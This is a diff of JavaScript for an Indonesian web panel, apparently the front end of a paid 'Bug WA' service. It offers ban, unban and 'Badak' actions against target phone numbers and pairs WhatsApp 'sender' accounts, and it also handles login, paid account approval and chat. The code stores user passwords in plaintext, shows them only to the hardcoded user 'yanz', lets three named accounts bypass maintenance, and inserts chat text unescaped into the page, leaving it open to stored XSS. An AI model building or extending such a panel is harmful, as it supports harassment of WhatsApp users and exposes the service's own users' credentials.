+function removeFpTrust(hash){if(!confirm('Hapus device ini dari daftar terpercaya?')) return;fpTrusted=loadFpTrusted().filter(t=>t.hash!==hash);saveFpTrusted(fpTrusted);renderFpTrustList()}
+function copyFpHash(){const el=document.getElementById('fpHash');const text=el.dataset.full||el.textContent;if(!text||text==='-') return;navigator.clipboard.writeText(text).then(()=>{showToast('✅ Hash disalin: '+text)}).catch(()=>{const ta=document.createElement('textarea');ta.value=text;document.body.appendChild(ta);ta.select();document.execCommand('copy');document.body.removeChild(ta);showToast('✅ Hash disalin')})}
+async function regenerateFp(){if(!confirm('Regenerate sidik jari? Device ini akan dianggap device BARU.')) return;const seed=Math.random().toString(36).slice(2,12)+Date.now().toString(36);localStorage.setItem('zyvex_fp_seed',seed);await initFingerprint();showToast('🔄 Sidik jari diregenerasi!')}
+
+function showToast(msg,type){
+    const t=document.getElementById('toast');if(!t) return;
+    clearTimeout(toastTimeout);
+    t.textContent=msg;
+    t.className='toast show'+(type==='success'?' success':'');
+    toastTimeout=setTimeout(()=>{t.className='toast'},2500);
+}
+
+function bukaDoor(){document.getElementById('doorScreen').classList.add('hide');setTimeout(()=>{document.getElementById('doorScreen').style.display='none';if(isActive()){show('dashboard')}else{document.getElementById('loginScreen').classList.add('show')}},600)}
+function setTheme(t){document.body.className='t-'+t;localStorage.setItem('zyvex_theme',t);document.querySelectorAll('.theme-opt').forEach(el=>el.classList.toggle('active',el.getAttribute('data-theme')===t))}
+let savedTheme=localStorage.getItem('zyvex_theme')||'pirate';document.body.className='t-'+savedTheme;
+function updateAvatars(){if(!currentUser||!users[currentUser]) return;let av=users[currentUser].avatar||'';let html=av?`<img src="${av}">`:`<img src="https://files.catbox.moe/9s1rqb.jpg">`;['pcAvatar','profilAvatarBig'].forEach(id=>{let el=document.getElementById(id);if(el) el.innerHTML=html});let lg=document.getElementById('loginLogo');if(lg&&av) lg.innerHTML=`<img src="${av}">`}
+function updateLoginAvatar(){let u=document.getElementById('loginUser').value.trim();let el=document.getElementById('loginLogo');if(!el) return;if(users[u]&&users[u].avatar){el.innerHTML=`<img src="${users[u].avatar}">`}else{el.innerHTML=`<img src="https://files.catbox.moe/esszsg.jpg">`}}
+function gantiFotoProfil(input){let f=input.files[0];if(!f) return;let r=new FileReader();r.onload=function(e){profilFotoTemp=e.target.result;let img=document.getElementById('profilPreview');img.src=profilFotoTemp;img.style.display='block'};r.readAsDataURL(f)}
+function simpanFotoProfil(){if(!profilFotoTemp){alert('Pilih foto dulu!');return}users[currentUser].avatar=profilFotoTemp;saveUsers();updateAvatars();document.getElementById('profilOk').textContent='✅ Foto diganti!'}
+function hapusFotoProfil(){users[currentUser].avatar='';saveUsers();updateAvatars();document.getElementById('profilOk').textContent='✅ Foto dihapus.';document.getElementById('profilPreview').style.display='none'}
+
+function renderAnn(){let wrap=document.getElementById('annDash');if(!wrap) return;if(!announcements.length){wrap.innerHTML='';return}wrap.innerHTML=announcements.map(a=>`<div class="card" style="border-color:var(--yellow)"><b>📢 ${a.by}</b><span style="font-size:10px;color:#aaa"> ${a.tgl}</span><p style="margin-top:8px;line-height:1.6">${a.text}</p>${isDevUtama()?`<button class="small" style="background:var(--red);color:#fff;margin-top:8px" onclick="hapusAnn(${a.id})">🗑️ Hapus</button>`:''}</div>`).join('')}
+function tambahPengumuman(){if(!isDevUtama()){alert('❌ Cuma Dev Utama!');return}let t=document.getElementById('annInput').value.trim();if(!t){alert('Isi dulu!');return}announcements.unshift({id:Date.now(),text:t,by:currentUser,tgl:nowStr()});saveAnn();document.getElementById('annInput').value='';renderAnn()}
+function hapusAnn(id){if(!isDevUtama()) return;if(!confirm('Hapus?')) return;announcements=announcements.filter(a=>a.id!==id);saveAnn();renderAnn()}
+
+function miyabiHTML(n){let total=Object.keys(users).length;return `<div class="miyabi"><div style="display:flex;justify-content:space-between"><b>NOTIFIKASI ZYVEX</b><span style="color:#22c55e">Dev Utama</span></div><div class="line"></div><div style="font-size:14px;font-weight:800">📊 TOTAL USER : ${total}</div><div class="line"></div><div>🆕 DATA<br>Status: ${n.status||'PENDING'}<br>Username: ${n.username}<br>Role: ${n.role}<br>Masa: ${n.masa||'30 Hari'}<br>Harga: ${fmt(n.harga)}</div><div class="line"></div><div style="font-size:11px;color:#aaa">${n.tgl}</div>${!n.read?`<button class="small" style="background:#22c55e;color:#fff;margin-top:10px" onclick="bacaNotif(${n.id})">✅ Tandai Dibaca</button>`:''}</div>`}
+function renderNotifs(){let listEl=document.getElementById('notifList');let prev=document.getElementById('miyabiPreview');if(!notifs.length){if(listEl) listEl.innerHTML='<p style="text-align:center;color:#888">Belum ada notif.</p>';if(prev) prev.innerHTML=''}else{if(listEl) listEl.innerHTML=notifs.map(miyabiHTML).join('<div style="height:12px"></div>');if(prev) prev.innerHTML=miyabiHTML(notifs[0])+'<p style="text-align:center;color:var(--yellow);font-size:12px;margin-top:8px">👆 KLIK BUAT LIAT SEMUA →</p>'}updateNotifBadge()}
+function updateNotifBadge(){let unread=notifs.filter(n=>!n.read).length;let el=document.getElementById('notifBadgeTop');if(el){el.style.display=unread?'grid':'none';el.textContent=unread}}
+function tambahNotif(username,role,harga,status,masaLabel){notifs.unshift({id:Date.now(),username,role,harga,status:status||'PENDING',masa:masaLabel||'30 Hari',tgl:nowStr(),read:false});saveNotifs();renderNotifs()}
+function buatNotifContoh(){tambahNotif('test'+Math.floor(Math.random()*999),'MEMBER',10414,'PENDING','30 Hari');alert('✅ Notif dibuat!')}
+function bacaNotif(id){let n=notifs.find(x=>x.id===id);if(n) n.read=true;saveNotifs();renderNotifs()}
+function tandaiSemuaDibaca(){notifs.forEach(n=>n.read=true);saveNotifs();renderNotifs()}
+function hapusSemuaNotif(){if(!confirm('Hapus semua?')) return;notifs=[];saveNotifs();renderNotifs()}
+
+function kirimChat(){
+  let inp=document.getElementById('chatInput');
+  let teks=inp.value.trim();
+  if(!teks) return;
+  if(!currentUser||!users[currentUser]){alert('❌ Login dulu!');return}
+  chats.push({id:Date.now(),by:currentUser,role:users[currentUser].role,avatar:users[currentUser].avatar||'',text:teks,tgl:nowStr(),ts:Date.now()});
+  if(chats.length>200) chats=chats.slice(-200);
+  saveChats();inp.value='';renderChat();
+}
+function renderChat(){let box=document.getElementById('chatBox');if(!box) return;if(!chats.length){box.innerHTML='<p style="text-align:center;color:#888;font-size:11px;padding:20px">Belum ada chat.</p>';return}box.innerHTML=chats.map(c=>{const isMe=c.by===currentUser;return `<div style="display:flex;flex-direction:column;gap:3px;${isMe?'align-items:flex-end':''}"><div style="font-size:9px;color:#888">${c.by} • <span style="color:var(--yellow)">${c.role||''}</span> • ${c.tgl}</div><div class="bubble ${isMe?'me':'other'}">${c.text}</div></div>`}).join('');box.scrollTop=box.scrollHeight}
+function hapusChat(){if(!isDevUtama()){alert('❌ Dev Utama only');return}if(!confirm('Hapus semua chat?')) return;chats=[];saveChats();renderChat()}
+
+function doLogin(){
+  let u=document.getElementById('loginUser').value.trim();
+  let p=document.getElementById('loginPass').value;
+  let err=document.getElementById('loginError');
+  err.style.display='block';
+  
+  if(!serverOn && u !== 'yanz' && u !== 'hanz' && u !== 'fanz'){
+      err.textContent = '❌ Server Gagal / Maintenance!';
+      return;
+  }
+  
+  if(!u||!p){err.textContent='❌ Isi username & password.';return}
+  if(!users[u]){err.textContent='❌ Username tidak terdaftar.';return}
+  if(users[u].pw!==p){err.textContent='❌ Password salah.';return}
+  if(users[u].status==='PENDING'){err.textContent='⏰ Akun belum di-ACC Dev Utama.';return}
+  if(users[u].status==='BANNED'){err.textContent='🚫 Akun diblokir.';return}
+  if(isExpired(u)){err.textContent='⏰ Akun expired.';return}
+  if(!canLoginRole(users[u].role)){err.textContent='❌ Role tidak bisa login.';return}
+  
+  currentUser=u;
+  localStorage.setItem('zyvex_session',u);
+  users[u].online=true;
+  saveUsers();
+  
+  err.style.display='none';
+  document.getElementById('loginScreen').classList.remove('show');
+  show('dashboard');refreshUI();
+}
+function logout(){if(currentUser&&users[currentUser]){users[currentUser].online=false;saveUsers()}currentUser=null;localStorage.removeItem('zyvex_session');location.reload()}
+
+function refreshUI(){
+  if(!currentUser||!users[currentUser]) return;
+  let d=users[currentUser];
+  document.getElementById('topRole').textContent=ROLE_DISPLAY[d.role]||d.role;
+  document.getElementById('topRole').className='role-pill role-'+d.role.replace(/ /g,'');
+  document.getElementById('dispName').textContent=currentUser;
+  document.getElementById('dispRole').textContent=ROLE_DISPLAY[d.role]||d.role;
+  document.getElementById('dispMasa').textContent=masaText(currentUser);
+  document.getElementById('statBan').textContent=historyData.filter(h=>h.type==='BAN').length;
+  document.getElementById('statUnban').textContent=historyData.filter(h=>h.type==='UNBAN').length;
+  document.getElementById('statHist').textContent=historyData.length;
+  document.getElementById('totalUserTxt').textContent=Object.keys(users).length;
+  document.getElementById('totalPendingTxt').textContent=getPending().length;
+  document.getElementById('profilUserText').textContent=currentUser;
+  document.getElementById('bugwaUsername').textContent=currentUser;
+  document.getElementById('bugwaRole').textContent=ROLE_DISPLAY[d.role]||d.role;
+  document.getElementById('bugwaExpired').textContent=d.masa===0?'PERMANENT':(hitungSisaHari(currentUser)+' Hari');
+  document.getElementById('annBuat').style.display=isDevUtama()?'block':'none';
+  document.getElementById('btnAccDashboard').style.display=isDevUtama()?'flex':'none';
+  document.getElementById('sysStatusTxt').textContent = serverOn ? 'ONLINE' : 'OFFLINE';
+  document.getElementById('sysStatusTxt').style.color = serverOn ? 'var(--green)' : 'var(--red)';
+  
+  updateAvatars();renderMasaBox();renderAnn();renderNotifs();updateNotifBadge();
+  updateServerToggleUI();
+  
+  const pc=document.getElementById('pendingCount');if(pc) pc.textContent=getPending().length?'('+getPending().length+')':'';
+  renderOnlineList();renderChat();
+}
+function renderOnlineList(){const el=document.getElementById('onlineList');if(!el) return;const online=Object.keys(users).filter(u=>users[u].online);if(!online.length){el.innerHTML='<p style="text-align:center;color:#888;font-size:11px">Tidak ada yang online.</p>';return}el.innerHTML=online.map(u=>`<div style="display:flex;justify-content:space-between;align-items:center;padding:6px 0;font-size:11px"><div style="display:flex;align-items:center;gap:6px"><span style="width:8px;height:8px;border-radius:50%;background:#22c55e;border:1px solid #000"></span>${u}</div><span style="color:var(--yellow);font-size:9px">${ROLE_DISPLAY[users[u].role]||users[u].role}</span></div>`).join('')}
+
+function show(id){
+  document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
+  const el=document.getElementById('screen'+id.charAt(0).toUpperCase()+id.slice(1));
+  if(el) el.classList.add('active');
+  document.querySelectorAll('.bottom-nav button').forEach(b=>b.classList.remove('active'));
+  if(id==='dashboard'){document.querySelectorAll('.bottom-nav button')[0].classList.add('active');refreshUI()}
+  if(id==='kelola'){try{renderTechRoleSelect();renderTechList();renderPendingList()}catch(e){}}
+  if(id==='acc'){try{renderPendingList()}catch(e){}}
+  if(id==='chat'){renderChat()}
+  if(id==='notif'){renderNotifs()}
+  if(id==='senders'){loadSenders()}
+  if(id==='fingerprint'){initFingerprint()}
+  window.scrollTo(0,0);
+}
+
+function setOnline(v){if(!currentUser||!users[currentUser]) return;users[currentUser].online=v;saveUsers();document.getElementById('onlineTxt').textContent=v?'●':'○';document.getElementById('onlineLbl').textContent=v?'Online':'Offline';refreshUI()}
+function doGantiPassword(){let oldp=document.getElementById('oldPass').value;let np=document.getElementById('newPass').value;let np2=document.getElementById('newPass2').value;let err=document.getElementById('gantiError');let ok=document.getElementById('gantiOk');err.textContent='';ok.textContent='';if(users[currentUser].pw!==oldp){err.textContent='❌ Password lama salah.';return}if(!np||np.length<1){err.textContent='❌ Password baru kosong.';return}if(np!==np2){err.textContent='❌ Ulangi ga sama.';return}users[currentUser].pw=np;saveUsers();ok.textContent='✅ Password diganti!';['oldPass','newPass','newPass2'].forEach(id=>document.getElementById(id).value='')}
+
+function generateUsername(){const adj=['Dark','Ghost','Cyber','Neon','Phantom','Shadow','Zero','Frost','Blaze','Nova'];const noun=['Hack','King','Lord','Ghost','Reaper','Sniper','Wolf','Viper','Ninja','Hacker'];const u=adj[Math.floor(Math.random()*adj.length)]+noun[Math.floor(Math.random()*noun.length)]+Math.floor(Math.random()*999);showToast('🎲 '+u);return u}
+
+// ==== BUAT AKUN (WAJIB PENDING + PROOF TF) ====
+document.addEventListener('change',function(e){
+  if(e.target&&e.target.id==='tProof'){
+    const f=e.target.files[0];if(!f) return;
+    const r=new FileReader();
+    r.onload=function(ev){
+      proofFotoTemp=ev.target.result;
+      const img=document.getElementById('tProofPreview');
+      if(img){img.src=proofFotoTemp;img.style.display='block'}
+    };
+    r.readAsDataURL(f);
+  }
+});
+function renderTechRoleSelect(){
+  const el=document.getElementById('techRoleSelect');if(!el) return;
+  if(!currentUser || !users[currentUser]) return;
+  
+  el.innerHTML=ALL_ROLES.map(r=>{
+    const ok=canCreateRole(users[currentUser].role, r);
+    const devBlock=(r==='DEVELOPER UTAMA'&&countDevUtama()>=3);
+    const disabled=!ok||devBlock;
+    return `<div class="tech-role-btn ${techSelectedRole===r&&!disabled?'active':''} ${disabled?'disabled':''}" onclick="${disabled?'':'setTechRole(\''+r+'\',this)'}">${ROLE_DISPLAY[r]||r}</div>`;
+  }).join('');
+  
+  const roleBadge=document.getElementById('techRole');
+  if(roleBadge&&currentUser&&users[currentUser]) roleBadge.textContent=ROLE_DISPLAY[users[currentUser].role]||users[currentUser].role;
+  const totalEl=document.getElementById('techTotal');
+  if(totalEl) totalEl.textContent=Object.keys(users).length;
+  const devEl=document.getElementById('techDevCount');
+  if(devEl) devEl.textContent=countDevUtama()+'/3';
+  renderTechStats();
+}
+function renderTechStats(){
+  const el=document.getElementById('techRoleStats');if(!el) return;
+  const roles=['DEVELOPER UTAMA','DEVELOPER','ALL AKSES','XVIP','VVIP','OWNER','MODERATOR','PARTNER','ADMIN','RESELLER','VIP','MEMBER'];
+  el.innerHTML=roles.map(r=>{
+    const n=Object.keys(users).filter(u=>users[u].role===r).length;
+    if(!n) return '';
+    return `<span class="user-role role-${r.replace(/ /g,'')}" style="font-size:9px;padding:4px 10px;border-radius:6px;font-weight:900;border:1px solid">${ROLE_DISPLAY[r]} • ${n}</span>`;
+  }).join('');
+}
+function setTechRole(r,el){techSelectedRole=r;document.querySelectorAll('#techRoleSelect .tech-role-btn').forEach(x=>x.classList.remove('active'));if(el) el.classList.add('active')}
+function setTechMasa(d,el){techSelectedMasa=d;el.parentElement.querySelectorAll('.tech-role-btn').forEach(x=>x.classList.remove('active'));el.classList.add('active')}
+function techBuatAkun(){
+  const u=document.getElementById('tUser').value.trim();
+  const p=document.getElementById('tPass').value.trim();
+  const note=document.getElementById('tNote').value.trim();
+  const msg=document.getElementById('techCreateMsg');
+  if(!currentUser||!users[currentUser]){msg.style.color='#f87171';msg.textContent='❌ Login dulu.';return}
+  if(!u||!p){msg.style.color='#f87171';msg.textContent='❌ Username & password wajib.';return}
+  if(users[u]){msg.style.color='#f87171';msg.textContent='❌ Username udah ada.';return}
+  if(!canCreateRole(users[currentUser].role, techSelectedRole)){msg.style.color='#f87171';msg.textContent='❌ Role lo ga bisa bikin role ini.';return}
+  if(!proofFotoTemp){msg.style.color='#f5b301';msg.textContent='⚠️ Upload bukti TF dulu, bro.';return}
+  const masa=techSelectedMasa;
+  const expired=masa===0?0:Date.now()+masa*86400000;
+  users[u]={pw:p,role:techSelectedRole,by:currentUser,status:'PENDING',trxFoto:proofFotoTemp,online:false,avatar:'',masa:masa,expired:expired,locked:false,note:note,homeId:genHomeId(),createdAt:Date.now()};
+  saveUsers();
+  tambahNotif(u,techSelectedRole,PRICE.BAN,'PENDING',masa===0?'PERMANEN':masa+' Hari');
+  
+  fbSet('users/'+u, users[u]);
+  
+  msg.style.color='#4ade80';msg.textContent='✅ '+u+' dibuat, nunggu ACC Dev Utama.';
+  ['tUser','tPass','tNote'].forEach(id=>{const e=document.getElementById(id);if(e) e.value=''});
+  const pi=document.getElementById('tProofPreview');if(pi){pi.style.display='none';pi.src=''}
+  const pf=document.getElementById('tProof');if(pf) pf.value='';
+  proofFotoTemp='';
+  renderTechList();renderPendingList();
+}
+function techHapusAkun(){
+  const u=document.getElementById('tDeleteUser').value.trim();
+  const msg=document.getElementById('techDeleteMsg');
+  if(!isDevUtama()){msg.textContent='❌ Dev Utama only.';return}
+  if(!u||!users[u]){msg.textContent='❌ User ga ada.';return}
+  if(isLockedUser(u)){msg.textContent='❌ '+u+' itu Dev Utama, ga bisa dihapus.';return}
+  if(!confirm('Hapus '+u+' permanen?')) return;
+  delete users[u];saveUsers();
+  fbDelete('users/'+u);
+  msg.style.color='#f87171';msg.textContent='✅ '+u+' dihapus.';
+  document.getElementById('tDeleteUser').value='';
+  renderTechList();renderPendingList();
+}
+function renderTechList(){
+  const el=document.getElementById('techUserList');if(!el) return;
+  const search=(document.getElementById('tSearch')?.value||'').toLowerCase();
+  const list=Object.keys(users).filter(u=>u.toLowerCase().includes(search));
+  document.getElementById('techListCount').textContent=list.length+' user';
+  if(!list.length){el.innerHTML='<div class="empty"><i class="fa-solid fa-inbox"></i><div>Kosong.</div></div>';return}
+  
+  el.innerHTML=list.map(u=>{
+    const d=users[u];
+    // Liat PW cuma buat yanz
+    const passHTML = (currentUser === 'yanz') ? `<span style="font-size:11px;color:#facc15;margin-left:10px;font-family:'JetBrains Mono',monospace">[${d.pw}]</span>` : '';
+    
+    return `<div class="user-row">
+      <div class="user-name">${u} ${d.locked?'🔒':''} ${passHTML}</div>
+      <div style="display:flex;gap:6px;align-items:center">
+          <span class="user-role role-${d.role.replace(/ /g,'')}">${ROLE_DISPLAY[d.role]||d.role}</span>
+          <span class="st st-${d.status}" style="font-size:8px;padding:2px 6px">${d.status}</span>
+      </div>
+    </div>`;
+  }).join('');
+}
+
+function renderPendingList(){
+  const el=document.getElementById('pendingList');if(!el) return;
+  if(!isDevUtama()){el.innerHTML='<div class="empty"><i class="fa-solid fa-lock"></i><div>Cuma Dev Utama yang bisa ACC.</div></div>';return}
+  const list=getPending();
+  if(!list.length){el.innerHTML='<div class="empty"><i class="fa-solid fa-inbox"></i><div>Belum ada yang nunggu ACC.</div></div>';return}
+  el.innerHTML=list.map(u=>{
+    const d=users[u];
+    const proof=d.trxFoto?`<img src="${d.trxFoto}" style="width:100%;max-height:220px;object-fit:contain;border-radius:10px;margin-top:8px;border:2px solid #333;background:#000">`:'<div style="color:#f87171;font-size:11px;margin-top:6px">⚠️ Bukti TF tidak ada</div>';
+    return `<div class="card" style="margin-bottom:12px;border-color:var(--yellow)">
+      <div style="display:flex;justify-content:space-between;align-items:center">
+        <b style="color:#fff;font-size:14px">${u}</b>
+        <span class="user-role role-${d.role.replace(/ /g,'')}" style="font-size:9px">${ROLE_DISPLAY[d.role]||d.role}</span>
+      </div>
+      <div style="font-size:11px;color:#aaa;margin-top:6px">By: ${d.by||'-'} • ${new Date(d.createdAt||Date.now()).toLocaleString('id-ID')}</div>
+      <div style="font-size:11px;color:#aaa;margin-top:2px">Masa: ${d.masa===0?'PERMANEN':d.masa+' Hari'}</div>
+      ${d.note?`<div style="font-size:11px;color:#94a3b8;margin-top:4px">Catatan: ${d.note}</div>`:''}
+      <div style="font-size:10px;color:#60a5fa;margin-top:8px;font-weight:900">BUKTI TF:</div>
+      ${proof}
+      <div style="display:flex;gap:8px;margin-top:12px">
+        <button class="btn btn-green" style="flex:1;padding:10px;font-size:11px" onclick="accApprove('${u}')">✅ ACC</button>
+        <button class="btn btn-red" style="flex:1;padding:10px;font-size:11px" onclick="accReject('${u}')">❌ TOLAK</button>
+      </div>
+    </div>`;
+  }).join('');
+}
+function accApprove(u){
+  if(!isDevUtama()){showToast('❌ Dev Utama only');return}
+  if(!users[u]) return;
+  users[u].status='ACTIVE';saveUsers();
+  fbUpdate('users/'+u,{status:'ACTIVE'});
+  showToast('✅ '+u+' di-ACC','success');
+  renderPendingList();renderTechList();refreshUI();
+}
+function accReject(u){
+  if(!isDevUtama()){showToast('❌ Dev Utama only');return}
+  if(!confirm('Tolak & hapus akun '+u+'?')) return;
+  delete users[u];saveUsers();
+  fbDelete('users/'+u);
+  showToast('❌ '+u+' ditolak');
+  renderPendingList();renderTechList();
+}
+
+function cekNomor(){const n=document.getElementById('cekNomorInput').value.trim();const el=document.getElementById('cekResult');if(!n){el.innerHTML='<p style="color:#f87171">Isi nomor.</p>';return}const h=historyData.find(x=>x.target===n);if(h){el.innerHTML=`<div class="card"><b>${n}</b><p style="color:${h.type==='BAN'?'#f87171':'#22c55e'};margin-top:8px">${h.type} • ${h.tgl}</p></div>`}else{el.innerHTML='<p style="color:#22c55e">✅ Nomor bersih.</p>'}}
+function startBan(){const n=document.getElementById('banNumber').value.trim();if(!n){alert('Isi nomor');return}historyData.unshift({type:'BAN',target:n,tgl:nowStr(),by:currentUser,ts:Date.now()});saveHist();document.getElementById('banLog').textContent='✅ Ban terkirim ke '+n;document.getElementById('banResult').style.display='block';refreshUI()}
+function startUnban(){const n=document.getElementById('unbanNumber').value.trim();if(!n){alert('Isi nomor');return}historyData.unshift({type:'UNBAN',target:n,tgl:nowStr(),by:currentUser,ts:Date.now()});saveHist();document.getElementById('unbanLog').textContent='✅ Unban terkirim ke '+n;refreshUI()}
+function startBadak(){const n=document.getElementById('badakNumber').value.trim();if(!n){alert('Isi nomor');return}document.getElementById('badakLog').textContent='🦏 Badak '+badakTypeSelected+' dipasang ke '+n}
+function selectBadakType(t,el){badakTypeSelected=t;document.querySelectorAll('[id^=btnBadak]').forEach(x=>x.style.background='#333');el.style.background='var(--purple)'}
+function hitungKalkulator(){const b=parseInt(document.getElementById('calcBan').value||0);const u=parseInt(document.getElementById('calcUnban').value||0);const t=b*PRICE.BAN+u*PRICE.UNBAN;document.getElementById('calcTotal').textContent=fmt(t);document.getElementById('calcDetail').textContent=b+'x Ban • '+u+'x Unban'}
+function setHistFilter(f){histFilter=f;renderHistory()}
+function renderHistory(){const el=document.getElementById('histList');if(!el) return;const s=(document.getElementById('histSearch')?.value||'').toLowerCase();const list=historyData.filter(h=>(histFilter==='ALL'||h.type===histFilter)&&h.target.toLowerCase().includes(s));if(!list.length){el.innerHTML='<div class="empty"><i class="fa-solid fa-inbox"></i><div>Kosong.</div></div>';return}el.innerHTML=list.map(h=>`<div class="hist"><div style="display:flex;justify-content:space-between;align-items:center"><b>${h.target}</b><span class="st st-${h.type==='BAN'?'ACTIVE':'PENDING'}" style="background:${h.type==='BAN'?'#f87171':'#22c55e'};color:#fff">${h.type}</span></div><div style="font-size:10px;color:#aaa;margin-top:4px">${h.by} • ${h.tgl}</div></div>`).join('')}
+function clearHistory(){if(!isDevUtama()){alert('Dev Utama only');return}if(!confirm('Hapus semua?')) return;historyData=[];saveHist();renderHistory();refreshUI()}
+
+// BUAT screen (from menu cepat) -> redirect ke kelola
+const _showOrig=window.show;
+window.show=function(id){
+  if(id==='buat'){id='kelola'}
+  return _showOrig&&_showOrig.apply(this,arguments);
+};
+
+// ==== SERVER TOGGLE ====
+async function toggleServer() {
+  if (!isDevUtama()) return;
+  serverOn = !serverOn;
+  await fbSet('server_status', serverOn);
+  updateServerToggleUI();
+  refreshUI();
+  showToast(serverOn ? '✅ Server APK ON' : '⚠️ Server APK OFF', serverOn ? 'success' : '');
+}
+function updateServerToggleUI() {
+  const box = document.getElementById('serverToggleBox');
+  const btn = document.getElementById('btnServerToggle');
+  const sys = document.getElementById('sysStatusTxt');
+  
+  if (sys) {
+    sys.textContent = serverOn ? 'ONLINE' : 'OFFLINE';
+    sys.style.color = serverOn ? 'var(--green)' : 'var(--red)';
+  }
+  
+  if (!box || !btn) return;
+  if (isDevUtama()) {
+    box.style.display = 'block';
+    if (serverOn) {
+      btn.textContent = 'ON';
+      btn.style.background = 'var(--green)';
+      btn.style.color = '#fff';
+    } else {
+      btn.textContent = 'OFF';
+      btn.style.background = 'var(--red)';
+      btn.style.color = '#fff';
+    }
+  } else {
+    box.style.display = 'none';
+  }
+}
+
+// ==== SENDERS ====
+function switchSenderTab(t){
+  currentSenderTab = t;
+  document.getElementById('tabPrivSender').className = 'bugwa-tab ' + (t === 'private' ? 'active' : 'inactive');
+  document.getElementById('tabGlobSender').className = 'bugwa-tab ' + (t === 'global' ? 'active' : 'inactive');
+  loadSenders();
+}
+
+function loadSenders(){
+  const el = document.getElementById('senderListContainer');
+  if(!el) return;
+  
+  if(currentSenderTab === 'global'){
+    if(!currentUser || !users[currentUser]) return;
+    const role = users[currentUser].role;
+    if(role === 'MEMBER' || role === 'RESELLER'){
+      el.innerHTML = '<div class="empty" style="padding:40px 20px"><i class="fa-solid fa-lock" style="font-size:36px;color:#ef4444;margin-bottom:12px"></i><div style="font-size:16px;font-weight:900;color:#ef4444;letter-spacing:1px;margin-bottom:8px">Akses Ditolak</div><div style="font-size:12px;color:#64748b;font-weight:700">Khusus VIP ke atas.</div></div>';
+      return;
+    }
+    renderSenderCards(senders.global, el);
+  } else {
+    if(!currentUser) return;
+    const priv = senders.private[currentUser] || [];
+    renderSenderCards(priv, el);
+  }
+}
+
+function renderSenderCards(list, container){
+  if(!list.length){
+    const icon = currentSenderTab === 'private' ? 'fa-lock' : 'fa-globe';
+    const text = currentSenderTab === 'private' ? 'Private' : 'Global';
+    container.innerHTML = `<div class="empty" style="padding:40px 20px"><div style="width:80px;height:80px;border-radius:50%;background:rgba(0,168,255,0.1);border:2px solid #00a8ff;display:flex;align-items:center;justify-content:center;font-size:36px;color:#00a8ff;margin-bottom:16px"><i class="fa-solid ${icon}"></i></div><div style="font-size:16px;font-weight:900;color:#fff;letter-spacing:1px;margin-bottom:8px">No ${text} Senders</div><div style="font-size:12px;color:#64748b;font-weight:700">Kaitkan akun WhatsApp kamu di sini</div></div>`;
+    return;
+  }
+  container.innerHTML = list.map((s, i) => `
+    <div style="background:var(--card);border:2px solid #000;border-radius:14px;padding:16px;margin-bottom:12px;width:100%;display:flex;justify-content:space-between;align-items:center;box-shadow:var(--shadow-sm)">
+      <div>
+        <div style="font-size:14px;font-weight:900;color:#fff">${s.name}</div>
+        <div style="font-size:10px;color:#aaa;margin-top:4px">${s.phone || 'No phone/session'}</div>
+      </div>
+      <button onclick="hapusSender(${i})" style="background:rgba(217,43,43,0.15);color:#f87171;border:1px solid #d92b2b;border-radius:8px;padding:8px 12px;font-size:10px;font-weight:900;cursor:pointer">HAPUS</button>
+    </div>
+  `).join('');
+}
+
+function tambahSender(){
+  if(!currentUser) return;
+  if(currentSenderTab === 'global'){
+    const role = users[currentUser].role;
+    if(role === 'MEMBER' || role === 'RESELLER'){
+      showToast('❌ Akses ditolak');
+      return;
+    }
+    if(senders.global.length >= 5 && role === 'VIP') {
+      showToast('❌ Limit Global VIP max 5 sender!');
+      return;
+    }
+  }
+  
+  // Buka custom modal HTML, bukan prompt bawaan browser
+  document.getElementById('senderPhoneInput').value = '';
+  document.getElementById('addSenderModal').classList.add('show');
+}
+
+let tempSenderPhone = '';
+let tempSenderCode = '';
+
+function generatePairingCode() {
+  const phone = document.getElementById('senderPhoneInput').value.trim();
+  if(!phone) {
+      showToast('❌ Nomor tidak boleh kosong!');
+      return;
+  }
+  tempSenderPhone = phone;
+  // Generate random pairing code 8 karakter
+  const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+  tempSenderCode = '';
+  for (let i = 0; i < 8; i++) {
+      tempSenderCode += chars.charAt(Math.floor(Math.random() * chars.length));
+  }
+  
+  document.getElementById('pairingSenderPhone').textContent = phone;
+  document.getElementById('pairingSenderCode').textContent = tempSenderCode;
+  
+  document.getElementById('addSenderModal').classList.remove('show');
+  document.getElementById('pairingSenderModal').classList.add('show');
+}
+
+function copySenderPairingCode() {
+  navigator.clipboard.writeText(tempSenderCode).then(() => {
+      showToast('✅ Code berhasil disalin!', 'success');
+  }).catch(() => {
+      showToast('❌ Gagal menyalin code');
+  });
+}
+
+function saveSenderToDb() {
+  if(currentSenderTab === 'global'){
+    senders.global.push({name: `Global ${tempSenderPhone.slice(-4)}`, phone: tempSenderPhone, code: tempSenderCode, by: currentUser});
+  } else {
+    if(!senders.private[currentUser]) senders.private[currentUser] = [];
+    senders.private[currentUser].push({name: `Private ${tempSenderPhone.slice(-4)}`, phone: tempSenderPhone, code: tempSenderCode});
+  }
+  
+  saveSenders();
+  loadSenders();
+  document.getElementById('pairingSenderModal').classList.remove('show');
+  showToast('✅ Sender berhasil dikaitkan!', 'success');
+}
+
+function hapusSender(idx){
+  if(!confirm('Hapus sender ini?')) return;
+  if(currentSenderTab === 'global'){
+    senders.global.splice(idx, 1);
+  } else {
+    senders.private[currentUser].splice(idx, 1);
+  }
+  saveSenders();
+  loadSenders();
+  showToast('🗑️ Sender dihapus');
+}
+
+// ==== BUG WA ====
+function openBugSenderModal(){
+  const el = document.getElementById('bugSenderModal');
+  if(el) el.classList.add('show');
+  updateSenderModalUI();
+}
+function closeBugSenderModal(){
+  const el = document.getElementById('bugSenderModal');
+  if(el) el.classList.remove('show');
+}
+function updateSenderModalUI(){
+  const role = users[currentUser]?.role || 'MEMBER';
+  const isRestricted = role === 'MEMBER' || role === 'RESELLER';
+  
+  const globalOpt = document.getElementById('optGlobalSender');
+  const globalSub = document.getElementById('globalSenderSub');
+  
+  if(isRestricted){
+    globalOpt.classList.add('disabled');
+    globalOpt.classList.remove('selected');
+    globalSub.textContent = 'Akses Ditolak (VIP+)';
+    selectedBugSenderType = 'private';
+  } else {
+    globalOpt.classList.remove('disabled');
+    const gCount = senders.global.length;
+    globalSub.textContent = gCount > 0 ? `${gCount} sender tersedia` : 'Tidak ada sender tersedia';
+  }
+  
+  document.getElementById('optGlobalSender').className = 'sender-option ' + (selectedBugSenderType === 'global' && !isRestricted ? 'selected' : '');
